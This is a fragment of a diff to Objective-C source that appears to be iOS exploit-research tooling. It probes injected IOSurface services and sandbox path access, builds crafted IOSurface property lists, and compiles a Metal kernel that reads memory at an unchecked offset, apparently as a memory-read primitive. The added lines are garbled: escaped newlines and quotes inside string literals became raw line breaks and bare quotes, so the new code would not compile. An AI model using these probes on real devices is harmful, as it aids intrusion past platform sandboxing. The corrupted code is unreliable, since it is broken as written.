         (unsigned long long)gAgxSpan,
@@ -759,7 +1428,8 @@ static void run_injected_surface_audit_and_report(void) {
 
         NSArray *nbrs = entry[@"neighbors"] ?: @[];
         NSString *nbrJoined = (nbrs.count > 0) ? [nbrs componentsJoinedByString:@", "] : @"-";
-        [md appendFormat:@"| %@ | %@ | %@ | %@ | %@ |\n",
+        [md appendFormat:@"| %@ | %@ | %@ | %@ | %@ |
+",
          entry[@"service"],
          [entry[@"present"] boolValue] ? @"yes" : @"no",
          st,
@@ -767,9 +1437,15 @@ static void run_injected_surface_audit_and_report(void) {
          nbrJoined];
     }
 
-    [md appendString:@"\n## Sandbox & Environment Paths\n\n| Path | R | W | stat | mode |\n| --- | --- | --- | --- | --- |\n"];
+    [md appendString:@"
+## Sandbox & Environment Paths
+
+| Path | R | W | stat | mode |
+| --- | --- | --- | --- | --- |
+"];
     for (NSDictionary *p in pathEntries) {
-        [md appendFormat:@"| %@ | %d | %d | %d | %@ |\n",
+        [md appendFormat:@"| %@ | %d | %d | %d | %@ |
+",
          p[@"path"],
          [p[@"r_ok"] boolValue] ? 1 : 0,
          [p[@"w_ok"] boolValue] ? 1 : 0,
@@ -779,6 +1455,10 @@ static void run_injected_surface_audit_and_report(void) {
 
 #if OBSERVER_FOCUSED_DIFF_ENABLED
     run_focused_selector_and_registry_diff(reportObj, md);
+#endif
+
+#if OBSERVER_INFO_QUERY_AUDIT_ENABLED
+    run_info_query_and_masking_audit(reportObj, md);
 #endif
 
     NSError *jsonErr = nil;
@@ -855,15 +1535,18 @@ static void audit_candidate_addresses(void) {
 }
 
 static NSString *normal_xml(void) {
-    return @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
-           "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
-           "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
-           "<plist version=\"1.0\"><dict>"
+    return @"<?xml version="1.0" encoding="UTF-8"?>
+"
+           "<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "
+           ""http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+"
+           "<plist version="1.0"><dict>"
            "<key>IOSurfaceWidth</key><integer>64</integer>"
            "<key>IOSurfaceHeight</key><integer>64</integer>"
            "<key>IOSurfaceBytesPerElement</key><integer>4</integer>"
            "<key>IOSurfacePixelFormat</key><integer>1111970369</integer>"
-           "</dict></plist>\n";
+           "</dict></plist>
+";
 }
 
 typedef struct {
@@ -879,29 +1562,35 @@ static NSString *build_surface_xml_variant(surface_variant_t v, int variantMode)
     if (variantMode == 0) {
         if (v.bytesPerRow > 0) {
             return [NSString stringWithFormat:
-                    @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
-                    "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
-                    "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
-                    "<plist version=\"1.0\"><dict>"
+                    @"<?xml version="1.0" encoding="UTF-8"?>
+"
+                    "<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "
+                    ""http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+"
+                    "<plist version="1.0"><dict>"
                     "<key>IOSurfaceWidth</key><integer>%lld</integer>"
                     "<key>IOSurfaceHeight</key><integer>%lld</integer>"
                     "<key>IOSurfaceBytesPerElement</key><integer>%lld</integer>"
                     "<key>IOSurfacePixelFormat</key><integer>%lld</integer>"
                     "<key>IOSurfaceBytesPerRow</key><integer>%lld</integer>"
-                    "</dict></plist>\n",
+                    "</dict></plist>
+",
                     (long long)v.width, (long long)v.height,
                     (long long)v.bpe, (long long)v.pixelFormat, (long long)v.bytesPerRow];
         }
         return [NSString stringWithFormat:
-                @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
-                "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
-                "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
-                "<plist version=\"1.0\"><dict>"
+                @"<?xml version="1.0" encoding="UTF-8"?>
+"
+                "<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "
+                ""http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+"
+                "<plist version="1.0"><dict>"
                 "<key>IOSurfaceWidth</key><integer>%lld</integer>"
                 "<key>IOSurfaceHeight</key><integer>%lld</integer>"
                 "<key>IOSurfaceBytesPerElement</key><integer>%lld</integer>"
                 "<key>IOSurfacePixelFormat</key><integer>%lld</integer>"
-                "</dict></plist>\n",
+                "</dict></plist>
+",
                 (long long)v.width, (long long)v.height,
                 (long long)v.bpe, (long long)v.pixelFormat];
     }
@@ -920,29 +1609,35 @@ typedef struct {
 static NSString *build_matrix_surface_xml(surface_matrix_spec_t spec) {
     if (spec.bpr > 0) {
         return [NSString stringWithFormat:
-                @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
-                "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
-                "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
-                "<plist version=\"1.0\"><dict>"
+                @"<?xml version="1.0" encoding="UTF-8"?>
+"
+                "<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "
+                ""http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+"
+                "<plist version="1.0"><dict>"
                 "<key>IOSurfaceWidth</key><integer>%lld</integer>"
                 "<key>IOSurfaceHeight</key><integer>%lld</integer>"
                 "<key>IOSurfaceBytesPerElement</key><integer>%lld</integer>"
                 "<key>IOSurfacePixelFormat</key><integer>%lld</integer>"
                 "<key>IOSurfaceBytesPerRow</key><integer>%lld</integer>"
-                "</dict></plist>\n",
+                "</dict></plist>
+",
                 (long long)spec.width, (long long)spec.height,
                 (long long)spec.bpe, (long long)spec.pixelFormat, (long long)spec.bpr];
     }
     return [NSString stringWithFormat:
-            @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
-            "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
-            "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
-            "<plist version=\"1.0\"><dict>"
+            @"<?xml version="1.0" encoding="UTF-8"?>
+"
+            "<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "
+            ""http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+"
+            "<plist version="1.0"><dict>"
             "<key>IOSurfaceWidth</key><integer>%lld</integer>"
             "<key>IOSurfaceHeight</key><integer>%lld</integer>"
             "<key>IOSurfaceBytesPerElement</key><integer>%lld</integer>"
             "<key>IOSurfacePixelFormat</key><integer>%lld</integer>"
-            "</dict></plist>\n",
+            "</dict></plist>
+",
             (long long)spec.width, (long long)spec.height,
             (long long)spec.bpe, (long long)spec.pixelFormat];
 }
@@ -1406,13 +2101,20 @@ static bool create_read_pipeline(void) {
     if (!gDev) return false;
 
     NSString *src =
-        @"#include <metal_stdlib>\n"
-        "using namespace metal;\n"
-        "kernel void rd64(device ulong *buf [[buffer(0)]],\n"
-        "                 device ulong *out [[buffer(1)]],\n"
-        "                 constant long &delta [[buffer(2)]]) {\n"
-        "  out[0] = buf[delta / 8];\n"
-        "}\n";
+        @"#include <metal_stdlib>
+"
+        "using namespace metal;
+"
+        "kernel void rd64(device ulong *buf [[buffer(0)]],
+"
+        "                 device ulong *out [[buffer(1)]],
+"
+        "                 constant long &delta [[buffer(2)]]) {
+"
+        "  out[0] = buf[delta / 8];
+"
+        "}
+";
 
     NSError *err = nil;
     id<MTLLibrary> lib = [gDev newLibraryWithSource:src options:nil error:&err];
